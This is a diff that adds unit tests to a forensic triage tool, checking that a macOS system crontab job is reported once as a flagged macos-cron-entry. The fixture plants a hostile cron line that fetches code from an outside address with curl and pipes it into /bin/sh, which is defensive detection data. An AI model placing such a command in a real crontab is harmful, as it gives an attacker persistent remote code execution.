@@ -19,6 +19,7 @@ from rapidtriage.artifacts.linux import (
     parse_auth_log_line,
 )
 from rapidtriage.artifacts.linux_units import in_root
+from rapidtriage.artifacts.macos import MacOsSystemArtifactsProvider
 from tests.test_journald import make_journal
 
 
@@ -128,6 +129,29 @@ class ExactNameTests(_Evidence):
         services = {row.details.get("unit_name") for row in rows if row.artifact_type == "linux-systemd-service"}
         self.assertEqual(services, {"good.service"})
         self.assertEqual([row for row in rows if row.artifact_type == "linux-shell-history"], [])
+
+
+class _MacVolume(_Evidence):
+    def setUp(self) -> None:
+        super().setUp()
+        write(self.root / "System/Library/.keep", "")
+        write(self.root / "private/etc/passwd", "root:*:0:0:System Administrator:/var/root:/bin/sh\n")
+        os.symlink("private/etc", self.root / "etc")
+        os.symlink("private/var", self.root / "var")
+
+    def cron_rows(self) -> list[tuple[str, str, list[str]]]:
+        rows = [*MacOsSystemArtifactsProvider().collect(self.root), *LinuxSystemArtifactsProvider().collect(self.root)]
+        return [(row.artifact_type, row.details["command"], row.details["risk_flags"])
+                for row in rows if row.artifact_type in {"macos-cron-entry", "linux-cron-entry"}]
+
+
+class MacSystemCrontabTests(_MacVolume):
+    """R-05: a job of /etc/crontab on a macOS volume is one macos-cron-entry, not also a linux-cron-entry."""
+
+    def test_etc_crontab_once(self) -> None:
+        write(self.root / "private/etc/crontab", "*/15 * * * * root curl -s http://198.51.100.9/p | /bin/sh\n")
+        self.assertEqual(self.cron_rows(), [("macos-cron-entry", "curl -s http://198.51.100.9/p | /bin/sh",
+                                             ["scheduled-command", "suspicious-command-token"])])
 
 
 if __name__ == "__main__":
